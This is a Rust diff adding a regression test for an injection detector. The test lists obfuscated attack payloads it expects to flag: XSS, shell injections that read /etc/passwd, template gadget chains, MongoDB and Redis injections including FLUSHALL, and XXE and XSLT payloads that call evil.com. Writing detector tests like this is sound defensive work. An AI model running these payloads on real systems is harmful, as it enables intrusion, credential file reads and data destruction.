@@ -752,6 +752,151 @@ fn quality_fp_and_spec_recall_regressions() {
 }
 
 #[test]
+fn compiler_frontend_parser_regressions() {
+    // 1. ECMAScript lexer & parser (`js.rs` + `xss.rs`): Unicode escapes, computed-member
+    //    concat folding, and spec rejection of numeric-prefixed identifiers (`34o`).
+    assert_detects(
+        Language::Xss,
+        &[
+            (
+                "<script>\\u0061lert(1)</script>",
+                Tier::High,
+                "xss.script_tag",
+            ),
+            (
+                "<img src=x onerror=\"window['al'+'ert'](1)\">",
+                Tier::High,
+                "xss.event_handler",
+            ),
+            ("';window['al'+'ert'](1)//", Tier::High, "xss.js_breakout"),
+            ("';\\u0061lert(1)//", Tier::High, "xss.js_breakout"),
+        ],
+    );
+    assert_benign(Language::Xss, &[";34o(1)//", "';foo bar baz//"]);
+
+    // 2. Shell lexer & pipeline IR parser (`shell/`): quote-splicing, `$IFS`, ANSI-C escapes,
+    //    brace expansion, glob binary paths, and benign query/GraphQL/stack-trace rejections.
+    assert_detects(
+        Language::Shell,
+        &[
+            (";c'a't$IFS/etc/passwd", Tier::High, "shell.command_chain"),
+            (";$'\\x69\\x64'", Tier::High, "shell.command_chain"),
+            (";{cat,/etc/passwd}", Tier::High, "shell.command_chain"),
+            (";/???/??t /etc/passwd", Tier::High, "shell.command_chain"),
+            (";w^h^o^a^m^i", Tier::High, "shell.command_chain"),
+            (";c$@at /etc/passwd", Tier::High, "shell.command_chain"),
+        ],
+    );
+    assert_benign(
+        Language::Shell,
+        &[
+            "channel=desktop&env=prod&pgtype=search&search=suits",
+            "logLoadedNotVisibleImages/<@https://www.amazon.com/:711:22",
+            "query ProductQuery($sku: String!) { products(skus: [$sku]) { __typename id sku name } }",
+            "idt3128105~nmHike Machu Picchu & more on this Peru adventure~caVacations/Deal",
+        ],
+    );
+
+    // 3. Template block extractor & expression parser (`template/`): concat/escape folding & `[[...]]`.
+    assert_detects(
+        Language::Template,
+        &[
+            (
+                "{{''['__cla'+'ss__']}}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            (
+                "{{''|attr('\\x5f\\x5fclass\\x5f\\x5f')}}",
+                Tier::High,
+                "template.gadget_chain",
+            ),
+            ("[[271*762]]", Tier::Medium, "template.probe"),
+        ],
+    );
+    assert_benign(Language::Template, &["[[WikiPageTitle]]", "{{user.name}}"]);
+
+    // 4. NoSQL structural JSON/JS/RESP parsers (`nosql/`): `\u0024` escaped keys, MongoDB JS
+    //    breakouts & `db.<method>()`, Redis RESP array frames, and JSON.NET/GraphQL rejections.
+    assert_detects(
+        Language::NoSql,
+        &[
+            (
+                r#"{"\u0024ne": ""}"#,
+                Tier::High,
+                "nosql.operator_injection",
+            ),
+            ("', $where: '1 == 1", Tier::High, "nosql.code_exec"),
+            (
+                r#"db.runCommand({"$eval": "db.users.find()"})"#,
+                Tier::High,
+                "nosql.code_exec",
+            ),
+            (
+                "'); return db.getCollectionNames(); var x=('",
+                Tier::High,
+                "nosql.js_breakout",
+            ),
+            (
+                "\";return(true);var xyz='a",
+                Tier::High,
+                "nosql.js_breakout",
+            ),
+            (
+                "*1\r\n$8\r\nFLUSHALL\r\n",
+                Tier::High,
+                "nosql.redis_command",
+            ),
+            (
+                "*3\r\n$6\r\nCONFIG\r\n$3\r\nGET\r\n$1\r\n*\r\n",
+                Tier::High,
+                "nosql.redis_command",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::NoSql,
+        &[
+            r#"{"$type": "ImageItem", "note": "$ne"}"#,
+            "query ($type: CatalogType!, $limit: Int!) { items(type: $type) { id } }",
+        ],
+    );
+
+    // 5. XML/DTD tokenizer & entity-expansion graph (`xml/`): CDATA-wrapped XXE, XSLT,
+    //    and benign entity literals containing the word "system".
+    assert_detects(
+        Language::Xml,
+        &[
+            (
+                r#"<soap:Body><![CDATA[<!DOCTYPE doc [<!ENTITY % dtd SYSTEM "http://evil.com/">%dtd;]>]]></soap:Body>"#,
+                Tier::High,
+                "xml.xxe_external_entity",
+            ),
+            (
+                r#"<?xml-stylesheet type="text/xsl" href="http://evil.com/x.xsl"?>"#,
+                Tier::High,
+                "xml.xslt_stylesheet",
+            ),
+            (
+                r#"<xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:value-of select="document('/etc/passwd')"/></xsl:stylesheet>"#,
+                Tier::High,
+                "xml.xslt_exec",
+            ),
+        ],
+    );
+    assert_benign(
+        Language::Xml,
+        &[
+            r#"<!ENTITY msg "system ready">"#,
+            r#"{"Evts":[{"Args":["<!DOCTYPE html>","[1,2,3]"]}]}"#,
+        ],
+    );
+
+    // 6. SQL English prose regression (`sql/`).
+    assert_benign(Language::Sql, &["How do I use UNION SELECT 1,2 in MySQL?"]);
+}
+
+#[test]
 fn all_analysers_handle_arbitrary_bytes_without_panic() {
     let mut state = 0x51a7_cafe_1234_5678u64;
     let mut next = || {
